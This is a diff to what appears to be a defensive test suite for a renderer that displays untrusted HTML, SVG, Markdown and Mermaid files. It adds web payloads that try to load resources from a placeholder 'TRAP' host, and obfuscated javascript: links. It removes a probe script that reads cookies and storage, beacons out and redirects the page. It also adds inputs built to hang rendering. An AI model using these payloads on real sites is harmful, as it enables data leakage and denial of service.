@@ -102,6 +102,45 @@ export const ATTACKS: readonly Attack[] = [
     isHeldByRule: true,
   },
   {
+    name: "a style that loads another one and hides its order",
+    file: "a.html",
+    text: String.raw`<style>@\69mport "TRAP/s.css";</style><p>one</p>`,
+    sees: "one",
+    isHeldByRule: true,
+  },
+  {
+    name: "a style with pictures where nobody looks for them",
+    file: "a.html",
+    text: `<style>ul{list-style-image:url(TRAP/l.png)}p{float:left;border:9px solid;border-image-source:image-set(url(TRAP/i.png) 1x);shape-outside:url(TRAP/s.png)}p::before{content:url(TRAP/c.png)}</style><ul><li>one</li></ul><p>two</p>`,
+    sees: "one",
+    isHeldByRule: true,
+  },
+  {
+    name: "old words for a picture behind a table",
+    file: "a.html",
+    text: `<table background="TRAP/t.png"><tr><td background="TRAP/d.png">one</td></tr></table>`,
+    sees: "one",
+    isHeldByRule: true,
+  },
+  {
+    name: "a picture in a tree of its own",
+    file: "a.html",
+    text: `<p>one</p><div><template shadowrootmode="open"><img src="TRAP/i.png"></template></div>`,
+    sees: "one",
+  },
+  {
+    name: "other files that a page names",
+    file: "a.html",
+    text: `<link rel="modulepreload" href="TRAP/m.js"><link rel="manifest" href="TRAP/m.json"><link rel="icon" href="TRAP/i.ico"><p>one</p>`,
+    sees: "one",
+  },
+  {
+    name: "a guess which page comes next",
+    file: "a.html",
+    text: `<script type="speculationrules">{"prefetch":[{"source":"list","urls":["TRAP/next"],"eagerness":"immediate"}]}</script><p>one</p>`,
+    sees: "one",
+  },
+  {
     name: "a connection that is opened early",
     file: "a.html",
     text: `<link rel="preconnect" href="TRAP"><p>one</p>`,
@@ -134,6 +173,18 @@ export const ATTACKS: readonly Attack[] = [
     sees: "one",
   },
   {
+    name: "a frame in a frame that brings its page with it",
+    file: "a.html",
+    text: `<p>one</p><iframe srcdoc="<iframe srcdoc='&lt;img src=TRAP/i.png&gt;'></iframe>"></iframe>`,
+    sees: "one",
+  },
+  {
+    name: "a page inside of an address",
+    file: "a.html",
+    text: `<p>one</p><iframe src="data:text/html,<img src='TRAP/i.png'>"></iframe><object data="data:text/html,<img src='TRAP/o.png'>"></object>`,
+    sees: "one",
+  },
+  {
     name: "an object",
     file: "a.html",
     text: `<p>one</p><object data="TRAP/o"></object><embed src="TRAP/e">`,
@@ -153,6 +204,14 @@ export const ATTACKS: readonly Attack[] = [
     text: `<form action="TRAP/f" method="post"><input name="code" value="1"><button>one</button></form>`,
     sees: "one",
     press: "one",
+  },
+  {
+    name: "a button that is a picture and one with an address of its own",
+    file: "a.html",
+    text: `<input type="image" src="TRAP/i.png" alt="two" form="f"><button formaction="TRAP/f" formmethod="post" form="f">one</button><form id="f"></form>`,
+    sees: "one",
+    press: "one",
+    isHeldByRule: true,
   },
   {
     name: "a link over the whole page",
@@ -201,6 +260,19 @@ export const ATTACKS: readonly Attack[] = [
     sees: "one",
     press: "one",
   },
+  {
+    name: "a drawing whose picture gets its address later",
+    file: "a.svg",
+    text: `<svg xmlns="http://www.w3.org/2000/svg" width="90" height="40"><image width="9" height="9"><set attributeName="href" to="TRAP/i.png"/></image><text y="20">one</text></svg>`,
+    sees: "one",
+  },
+  {
+    name: "a drawing with a style and a filter that load",
+    file: "a.svg",
+    text: `<svg xmlns="http://www.w3.org/2000/svg" width="90" height="40"><style>@import url("TRAP/s.css");</style><filter id="f"><feImage href="TRAP/f.png"/></filter><text y="20" filter="url(#f)">one</text></svg>`,
+    sees: "one",
+    isHeldByRule: true,
+  },
   // Texts with marks.
   {
     name: "a text with a picture and a page in it",
@@ -221,6 +293,20 @@ export const ATTACKS: readonly Attack[] = [
     text: "[https://example.com/](TRAP/elsewhere)\n",
     sees: "https://example.com/ (TRAP/elsewhere)",
     press: "https://example.com/",
+  },
+  {
+    name: "a text with links whose kind has a hidden sign in it",
+    file: "a.md",
+    text: `[one](java&#10;script:${encodeURIComponent(script)}) [two](&#1;javascript:${encodeURIComponent(script)}) [three](<java\tscript:x()>)\n`,
+    sees: "one",
+    press: "one",
+  },
+  {
+    name: "a text that names its addresses at the end",
+    file: "a.md",
+    text: `[one][x] ![two][y]\n\n[x]: TRAP/ref "title"\n[y]: TRAP/ref.png\n`,
+    sees: "one (TRAP/ref)",
+    press: "one",
   },
   // Diagrams.
   {
@@ -253,6 +339,22 @@ export const ATTACKS: readonly Attack[] = [
     isQuiet: true,
   },
   {
+    name: "a diagram with a picture",
+    file: "a.mmd",
+    text: `flowchart TD\n  A@{ img: "TRAP/i.png", label: "one", w: 60, h: 60 }\n  A --> B\n`,
+    sees: "one",
+    isQuiet: true,
+    isHeldByRule: true,
+  },
+  {
+    name: "a diagram of another kind with a link",
+    file: "a.mmd",
+    text: `classDiagram\n  class one\n  link one "TRAP/class" "tip" _top\n`,
+    sees: "one",
+    press: "one",
+    isQuiet: true,
+  },
+  {
     name: "a diagram in a text that calls a function",
     file: "a.md",
     text: '# one\n\n```mermaid\nflowchart TD\n  A --> B\n  click A call fetch("TRAP/call")\n```\n',
@@ -262,47 +364,16 @@ export const ATTACKS: readonly Attack[] = [
   },
 ];
 
-/**
- * What a program tries that already runs inside of the frame, as if every care before it had failed. It calls `say` with each thing that it
- * has reached.
- */
-export const INSIDE = `
-const reached = [];
-const word = document.currentScript.nonce;
-const tried = [];
-const tries = {
-  "the page around it": () => parent.document.title,
-  "the address of the page": () => String(top.location.href),
-  "cookies": () => document.cookie || (() => { throw new Error("none"); })(),
-  "the storage": () => localStorage.length,
-  "the storage of the session": () => sessionStorage.length,
-  "a data base": () => new Promise((done, fail) => { const asked = indexedDB.open("x"); asked.onsuccess = done; asked.onerror = fail; }),
-  "the server": async () => (await fetch(new URL("/api/v1/health", APP), { mode: "no-cors" })).type,
-  "the server with the cookie": async () => (await fetch(new URL("/api/v1/runs", APP), { credentials: "include" })).status,
-  "another address": async () => (await fetch("TRAP/fetch", { mode: "no-cors" })).type,
-  "a request of the old kind": () => new Promise((done, fail) => { const asked = new XMLHttpRequest(); asked.onload = done; asked.onerror = fail; asked.open("GET", "TRAP/xhr"); asked.send(); }),
-  "a beacon": () => navigator.sendBeacon("TRAP/beacon", "x") && new Promise((done, fail) => setTimeout(fail, 300)),
-  "a stream": () => new Promise((done, fail) => { const line = new EventSource("TRAP/events"); line.onopen = done; line.onerror = fail; }),
-  "a socket": () => new Promise((done, fail) => { const line = new WebSocket("TRAP/ws".replace("http", "ws")); line.onopen = done; line.onerror = fail; }),
-  "a picture": () => new Promise((done, fail) => { const one = new Image(); one.onload = done; one.onerror = fail; one.src = "TRAP/i.png"; }),
-  "a worker": () => new Promise((done, fail) => { const one = new Worker(URL.createObjectURL(new Blob(["postMessage(1)"]))); one.onmessage = done; one.onerror = fail; }),
-  "a worker for later": () => navigator.serviceWorker.register("/sw.js"),
-  "a program out of a text": () => new Function("return 1")(),
-  "another window": () => { if (open("TRAP/window") === null) throw new Error("none"); },
-  "a frame in the frame": () => new Promise((done, fail) => { const one = document.createElement("iframe"); one.onload = () => { setTimeout(fail, 300); }; one.src = "TRAP/frame"; document.body.append(one); setTimeout(fail, 600); }),
-  "a form": () => new Promise((done, fail) => { const one = document.createElement("form"); one.action = "TRAP/form"; one.method = "post"; document.body.append(one); one.submit(); setTimeout(fail, 300); }),
-  "the page around it, sent away": () => { top.location = "TRAP/top"; return new Promise((done, fail) => setTimeout(fail, 300)); },
-  "a call": async () => { const call = new RTCPeerConnection({ iceServers: [{ urls: "stun:127.0.0.1:CALL" }] }); call.createDataChannel("x"); await call.setLocalDescription(); await new Promise((done) => setTimeout(done, 1_500)); throw new Error("the trap says whether it was heard"); },
-  "a call out of a frame in the frame": () => new Promise((done, fail) => { const one = document.createElement("iframe"); one.srcdoc = '<script nonce="' + word + '">' + "const call = new RTCPeerConnection({ iceServers: [{ urls: 'stun:127.0.0.1:CALL' }] }); call.createDataChannel('x'); call.setLocalDescription();" + "</scr" + "ipt>"; document.body.append(one); setTimeout(fail, 1_500); }),
-  "a question of the browser": () => { if (!confirm("yes?")) throw new Error("none"); },
-  "the clipboard": () => navigator.clipboard.writeText("x"),
-  "the microphone": () => navigator.mediaDevices.getUserMedia({ audio: true }),
-};
-for (const [name, attempt] of Object.entries(tries)) {
-  tried.push(name);
-  // Some of them never answer when they are held.
-  const isOver = new Promise((done, fail) => setTimeout(fail, 2_500));
-  try { await Promise.race([attempt(), isOver]); reached.push(name); } catch { /* it was held */ }
-}
-document.getElementById("content").textContent = JSON.stringify({ tried, reached });
-`;
+/** Content that never comes to an end, or not for minutes. It wants nothing but the time of whoever draws it. */
+export const ENDLESS: readonly Pick<Attack, "name" | "file" | "text">[] = [
+  {
+    name: "columns in columns",
+    file: "endless.html",
+    text: `<p>one</p>${'<div style="columns:2;padding:1px">'.repeat(20)}${"a b ".repeat(200)}`,
+  },
+  {
+    name: "marks that belong to nothing",
+    file: "endless.md",
+    text: `one\n\n${"*a **b ".repeat(27_000)}\n`,
+  },
+];
